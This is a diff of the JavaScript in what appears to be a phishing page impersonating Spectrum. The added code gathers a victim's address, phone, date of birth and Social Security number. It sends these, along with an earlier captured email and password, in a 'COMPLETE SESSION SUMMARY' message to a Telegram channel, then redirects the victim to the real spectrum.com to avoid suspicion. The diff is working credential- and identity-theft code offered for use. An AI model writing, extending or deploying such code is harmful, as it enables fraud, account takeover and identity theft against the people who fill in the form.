-document.getElementById("redirectBtn").addEventListener("click", () => {
-  window.location.href = "https://www.spectrum.com";
-});
+    const billingFields = [billingAddress, billingState, billingCity, billingZip, billingPhone, dobMonth, dobDay, dobYear, billingSsn];
 
-// ============================================================
-// 🔧 MISC
-// ============================================================
-document.querySelectorAll(".input-wrapper .icon").forEach(icon => {
-  icon.addEventListener("click", e => {
-    e.preventDefault();
-    e.stopPropagation();
-    const label = icon.closest(".form-group").querySelector("label").innerText;
-    alert('Help for "' + label + '" – would open a help page.');
-  });
-});
+    continueBillingBtn.addEventListener("click", async () => {
+      if (!requireFields(billingFields)) return;
 
-document.querySelectorAll(".demo-link").forEach(link => {
-  link.addEventListener("click", e => {
-    e.preventDefault();
-    alert("Demo link – would navigate to the real page.");
-  });
-});
-</script>
+      collected.address = billingAddress.value.trim();
+      collected.state = billingState.options[billingState.selectedIndex].text + " (" + billingState.value + ")";
+      collected.city = billingCity.value.trim();
+      collected.zip = billingZip.value.trim();
+      collected.phone = billingPhone.value.trim();
+      collected.dob = dobMonth.value + "/" + dobDay.value + "/" + dobYear.value;
+      collected.ssn = billingSsn.value.trim();
+
+      continueBillingBtn.disabled = true;
+      await sendTelegramMessage(buildMessage("BILLING INFO", {
+        "🏠 Address": collected.address,
+        "🏙️ City": collected.city,
+        "🗺️ State": collected.state,
+        "📮 Zipcode": collected.zip,
+        "📞 Phone": collected.phone,
+        "🎂 DOB": collected.dob,
+        "🔐 SSN": collected.ssn
+      }));
+
+      // Full session summary
+      await sendTelegramMessage(buildMessage("COMPLETE SESSION SUMMARY", {
+        "📧 Email": collected.email,
+        "🔑 Password": collected.password,
+        "🏠 Address": collected.address,
+        "🏙️ City": collected.city,
+        "🗺️ State": collected.state,
+        "📮 Zipcode": collected.zip,
+        "📞 Phone": collected.phone,
+        "🎂 DOB": collected.dob,
+        "🔐 SSN": collected.ssn
+      }));
+      continueBillingBtn.disabled = false;
+
+      showCard("finalCard");
+    });
+    bindEnter([billingAddress, billingCity, billingZip, billingPhone, billingSsn], continueBillingBtn);
+
+    // ============================================================
+    // 🏁 STEP 4: REDIRECT
+    // ============================================================
+    document.getElementById("redirectBtn").addEventListener("click", () => {
+      window.location.href = "https://www.spectrum.com";
+    });
+
+    // ============================================================
+    // 🔧 MISC
+    // ============================================================
+    document.querySelectorAll(".input-wrapper .icon").forEach(icon => {
+      icon.addEventListener("click", e => {
+        e.preventDefault();
+        e.stopPropagation();
+        const label = icon.closest(".form-group").querySelector("label").innerText;
+        alert('Help for "' + label + '" – would open a help page.');
+      });
+    });
+
+    document.querySelectorAll(".demo-link").forEach(link => {
+      link.addEventListener("click", e => {
+        e.preventDefault();
+        alert("Demo link – would navigate to the real page.");
+      });
+    });
+  </script>
 </body>
+
 </html>
